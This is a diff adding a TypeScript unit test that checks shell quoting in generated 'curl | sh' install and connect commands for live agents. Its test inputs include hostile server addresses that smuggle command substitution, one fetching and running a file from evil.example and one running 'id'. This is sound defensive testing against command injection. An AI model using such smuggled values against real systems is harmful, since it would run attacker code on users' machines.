@@ -1,0 +1,20 @@
+import { expect, it } from "@effect/vitest";
+
+import { liveAgentCommands } from "./liveAgents.ts";
+
+it("keeps a server address from running as shell code in the lines people paste", () => {
+  expect(liveAgentCommands("http://192.168.1.20:13773/", "code", "pi").install).toBe(
+    "curl -fsSL http://192.168.1.20:13773/api/live-agents/install.sh | sh -s -- http://192.168.1.20:13773 pi",
+  );
+  const hostile = "http://$({curl,-so,x,evil.example};{sh,x}).evil.example:13773";
+  expect(liveAgentCommands(hostile, "code", "claude").install).toBe(
+    `curl -fsSL '${hostile}/api/live-agents/install.sh' | sh -s -- '${hostile}' claude`,
+  );
+  expect(liveAgentCommands("http://a'$(id)'.example", "code", "codex").connect).toBe(
+    `!curl -fsSL 'http://a'\\''$(id)'\\''.example/api/live-agents/codex.sh' | sh -s -- 'http://a'\\''$(id)'\\''.example' code`,
+  );
+  // An unquoted [ ] is a file pattern in zsh.
+  expect(liveAgentCommands("http://[::1]:13773", "code", "opencode").install).toContain(
+    "sh -s -- 'http://[::1]:13773' opencode",
+  );
+});
